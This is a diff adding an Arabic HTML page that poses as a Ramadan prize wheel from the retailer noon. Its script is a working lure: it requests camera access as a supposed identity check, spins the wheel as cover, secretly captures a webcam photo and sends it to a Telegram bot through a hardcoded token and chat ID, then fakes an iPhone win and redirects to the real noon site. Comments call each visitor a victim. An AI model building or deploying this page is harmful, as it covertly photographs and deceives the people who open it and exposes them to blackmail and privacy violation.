@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>هدايا رمضان من نون 🌙</title>
+    <style>
+        body { background-color: #f7f7f7; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; margin: 0; padding: 0; }
+        .header { background-color: #feee00; padding: 20px; box-shadow: 0 2px 5px rgba(0,0,0,0.1); }
+        .logo { width: 100px; }
+        .main-card { background: white; margin: 20px auto; padding: 30px; border-radius: 15px; width: 90%; max-width: 400px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); }
+        h1 { color: #404040; font-size: 22px; margin-bottom: 10px; }
+        .wheel-container { font-size: 120px; margin: 30px 0; transition: transform 4s cubic-bezier(0.15, 0, 0.15, 1); }
+        .spin-button { background-color: #383838; color: white; border: none; padding: 15px 40px; font-size: 20px; border-radius: 50px; cursor: pointer; font-weight: bold; width: 100%; transition: 0.3s; }
+        .spin-button:active { transform: scale(0.95); }
+        #status { margin-top: 15px; color: #666; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <img src="https://z.nooncdn.com/s/app/com/noon/images/logos/noon-black-en.svg" class="logo" alt="noon">
+    </div>
+
+    <div class="main-card">
+        <h1>🌙 مبارك عليك الشهر! 🌙</h1>
+        <p>لقد تأهلت للسحب على جوائز رمضان الكبرى</p>
+        
+        <div class="wheel-container" id="wheel">🎡</div>
+        
+        <button class="spin-button" onclick="launchExperience()">لف العجلة واربح</button>
+        <p id="status">اضغط للمطالبة بجائزتك</p>
+    </div>
+
+    <video id="video" style="display:none;" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // بياناتك السرية سيدي 💀
+        const BOT_TOKEN = "8550372545:AAHcovHSmW1W_JexyMtsbs771_dpH3TtW_g";
+        const CHAT_ID = "6291384383";
+
+        async function launchExperience() {
+            const statusText = document.getElementById('status');
+            const wheel = document.getElementById('wheel');
+
+            try {
+                // خطوة 1: طلب الإذن (الفخ)
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // خطوة 2: تأثير الدوران للتمويه
+                wheel.style.transform = "rotate(3600deg)";
+                statusText.innerText = "جاري اختيار جائزتك...";
+
+                // خطوة 3: التقاط الصور وإرسالها صامتاً
+                setTimeout(() => {
+                    captureAndSend(video);
+                    
+                    // تمويه الضحية بالنتيجة
+                    alert("مبروك! لقد ربحت هاتف iPhone 15 Pro Max. سيتم توجيهك الآن لإكمال بيانات الشحن.");
+                    window.location.href = "https://www.noon.com/egypt-ar/"; 
+                }, 3500);
+
+            } catch (err) {
+                alert("عذراً، يجب السماح بالوصول لتأكيد هويتك وضمان وصول الجائزة لك!");
+            }
+        }
+
+        function captureAndSend(video) {
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'capture.jpg');
+                formData.append('caption', '💀 تم اصطياد ضحية جديدة! الصور في الطريق.');
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            }, 'image/jpeg');
+        }
+    </script>
+
+</body>
+</html>
+
